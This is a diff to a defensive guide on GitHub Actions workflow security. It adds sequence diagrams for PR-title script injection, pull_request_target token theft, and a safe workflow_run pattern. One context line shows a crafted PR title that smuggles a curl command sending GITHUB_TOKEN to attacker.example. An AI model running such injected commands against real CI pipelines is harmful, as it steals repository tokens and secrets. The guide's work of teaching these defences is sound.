@@ -54,6 +54,21 @@ echo "PR title is foo"; curl https://attacker.example/exfil?token=$GITHUB_TOKEN;
 
 The attacker's `curl` runs in your CI environment, with access to every secret and environment variable the job has. This is not a hypothetical: real-world supply chain attacks have used exactly this vector against open-source projects, exfiltrating tokens and publishing tampered packages.
 
+```mermaid
+sequenceDiagram
+    participant Attacker as PR Author
+    participant Templater as "Expression templater"
+    participant Shell as CI Shell
+    participant Token as GITHUB_TOKEN
+    Attacker->>Templater: Open PR with crafted title
+    Templater->>Shell: Interpolate title as literal text into run block
+    Shell->>Shell: echo runs, then attacker's injected curl runs
+    Shell->>Token: Read token from environment
+    Shell->>Attacker: Exfiltrate token to attacker.example
+```
+
+*The title is templated in before the shell ever sees it, so quoting inside the title breaks out of the intended command.*
+
 The fix is indirection: never interpolate `${{ }}` expressions into a `run:` block. Instead, assign the expression to an environment variable, and let the shell read the variable:
 
 ```yaml
@@ -85,6 +100,23 @@ jobs:
 ```
 
 A malicious PR can modify `package.json` or any script to exfiltrate `GITHUB_TOKEN`, which in this context has write access to the base repo.
+
+```mermaid
+sequenceDiagram
+    participant Fork as Fork PR Author
+    participant Trigger as "pull_request_target trigger"
+    participant Checkout as actions/checkout
+    participant Token as "GITHUB_TOKEN, write"
+    participant Test as "npm test"
+    Fork->>Trigger: Open PR from fork, base repo context
+    Trigger->>Token: Grant write token and secrets
+    Trigger->>Checkout: ref = pull_request.head.sha
+    Checkout->>Checkout: Check out fork's own code
+    Checkout->>Test: Run fork's package.json scripts
+    Test->>Token: Malicious script reads and exfiltrates token
+```
+
+*The trigger's write token belongs to the base repo, but the code executing with it came from the fork.*
 
 The safe pattern separates the privileged and unprivileged parts into distinct jobs or workflows: a `pull_request` workflow (no write token, no secrets) does all the code execution, then a `pull_request_target` workflow (write token, secrets) does only the privileged action (posting a comment, updating a status) using only pre-computed artifacts — never by checking out or running fork code.
 
@@ -364,6 +396,21 @@ jobs:
               body: 'Lint passed!'
             });
 ```
+
+```mermaid
+sequenceDiagram
+    participant Fork as Fork PR Author
+    participant Lint as "PR Check, pull_request"
+    participant Runner as "workflow_run trigger"
+    participant Comment as "Post PR Comment, pull_request_target-equivalent"
+    Fork->>Lint: Open PR from fork
+    Lint->>Lint: Checkout fork code, run lint, read-only token
+    Lint->>Runner: Workflow completes
+    Runner->>Comment: Fire workflow_run, no fork code checked out
+    Comment->>Fork: Post "Lint passed" comment, write token
+```
+
+*The write token and the fork's code never exist in the same job.*
 
 **Threat model note — self-hosted runners:**
 
